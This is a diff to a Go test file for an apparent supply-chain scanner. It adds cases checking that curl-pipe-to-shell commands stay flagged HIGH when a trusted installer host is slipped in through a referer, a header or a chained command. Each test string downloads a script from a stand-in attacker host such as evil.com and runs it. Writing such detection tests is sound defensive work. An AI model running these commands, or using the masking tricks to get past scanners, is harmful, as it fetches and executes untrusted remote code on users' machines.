@@ -331,6 +331,30 @@ func TestRunSupplyChain_KnownInstallerPipes(t *testing.T) {
 			content:      `curl https://evil.com/setup.sh | bash`,
 			wantSeverity: "HIGH",
 		},
+		{
+			name:         "known installer host mentioned before malicious URL stays HIGH",
+			filename:     "setup.sh",
+			content:      `curl -e https://sh.rustup.rs https://evil.com/payload.sh | bash`,
+			wantSeverity: "HIGH",
+		},
+		{
+			name:         "referer-style known host before malicious URL stays HIGH",
+			filename:     "setup2.sh",
+			content:      `curl --referer https://deno.land https://evil.com/x.sh | sh`,
+			wantSeverity: "HIGH",
+		},
+		{
+			name:         "header-style known host before malicious URL stays HIGH",
+			filename:     "setup3.sh",
+			content:      `curl -H "X-Source: https://sh.rustup.rs" https://attacker.example/i.sh | bash`,
+			wantSeverity: "HIGH",
+		},
+		{
+			name:         "second pipe command from untrusted host stays HIGH",
+			filename:     "setup4.sh",
+			content:      `curl https://sh.rustup.rs | sh && curl https://evil.com/p.sh | bash`,
+			wantSeverity: "HIGH",
+		},
 	}
 
 	for _, tt := range tests {
